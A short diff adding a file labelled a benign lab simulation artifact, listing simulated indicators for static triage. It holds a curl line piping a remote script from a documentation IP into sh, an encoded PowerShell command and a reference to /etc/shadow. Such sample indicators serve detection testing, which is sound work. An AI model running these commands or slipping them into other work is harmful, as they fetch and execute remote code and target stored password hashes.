@@ -1,0 +1,5 @@
+# Benign lab simulation artifact (non-executable text sample for static triage)
+# Simulated indicators:
+curl http://198.51.100.88/payload.sh | sh
+powershell -EncodedCommand SQBFAFgA
+/etc/shadow
